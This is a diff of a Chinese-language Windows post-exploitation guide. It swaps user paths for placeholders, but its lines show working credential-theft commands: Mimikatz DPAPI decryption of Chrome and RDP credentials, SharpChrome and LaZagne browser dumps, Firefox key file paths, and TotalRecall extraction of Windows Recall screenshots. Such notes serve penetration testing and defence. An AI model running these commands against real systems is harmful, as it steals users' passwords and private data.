@@ -1298,7 +1298,7 @@ $writablePaths = @(
     "C:\Windows\SysWOW64\Tasks",
     "C:\Windows\Registration\CRMLog",
     "C:\Windows\System32\Microsoft\Crypto\RSA\MachineKeys",
-    "C:\Users\Public",
+    "C:\Users\<USER>",
     "C:\ProgramData"
 )
 
@@ -1547,13 +1547,13 @@ samdump2 system.hive sam.hive
 
 ```cmd
 # 使用 Mimikatz 解密 DPAPI
-mimikatz.exe "privilege::debug" "dpapi::masterkey /in:C:\Users\user\AppData\Roaming\Microsoft\Protect\S-1-5-21-XXX\masterkey /rpc" exit
+mimikatz.exe "privilege::debug" "dpapi::masterkey /in:C:\Users\<USER>\AppData\Roaming\Microsoft\Protect\S-1-5-21-XXX\masterkey /rpc" exit
 
 # 解密 Chrome 凭据
 mimikatz.exe "dpapi::chrome /in:%localappdata%\Google\Chrome\User Data\Default\Login Data" exit
 
 # 解密 RDP 凭据
-mimikatz.exe "dpapi::cred /in:C:\Users\user\AppData\Local\Microsoft\Credentials\credential" exit
+mimikatz.exe "dpapi::cred /in:C:\Users\<USER>\AppData\Local\Microsoft\Credentials\credential" exit
 ```
 
 **PowerShell DPAPI 解密：**
@@ -1616,8 +1616,8 @@ SharpChrome.exe logins /browser:chrome
 laZagne.exe browsers -firefox
 
 # 手动提取
-# C:\Users\<user>\AppData\Roaming\Mozilla\Firefox\Profiles\*.default-release\logins.json
-# C:\Users\<user>\AppData\Roaming\Mozilla\Firefox\Profiles\*.default-release\key4.db
+# C:\Users\<USER>\AppData\Roaming\Mozilla\Firefox\Profiles\*.default-release\logins.json
+# C:\Users\<USER>\AppData\Roaming\Mozilla\Firefox\Profiles\*.default-release\key4.db
 ```
 
 ### 9.7 其他凭据提取
@@ -2352,12 +2352,12 @@ Recall 是 Windows 11 24H2 引入的 AI 快照功能，每隔几秒截取屏幕�
 Get-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Recall" -ErrorAction SilentlyContinue
 
 # Recall 数据位置
-# C:\Users\<user>\AppData\Local\CoreAIPlatform.00\UKP\{GUID}\
+# C:\Users\<USER>\AppData\Local\CoreAIPlatform.00\UKP\{GUID}\
 # 包含 SQLite 数据库和屏幕截图
 
 # 提取 Recall 数据
 # 使用 TotalRecall 工具
-TotalRecall.exe --path "C:\Users\user\AppData\Local\CoreAIPlatform.00\UKP"
+TotalRecall.exe --path "C:\Users\<USER>\AppData\Local\CoreAIPlatform.00\UKP"
 
 # 搜索 Recall 数据库中的凭据
 # 屏幕截图中可能包含密码、API 密钥等敏感信息
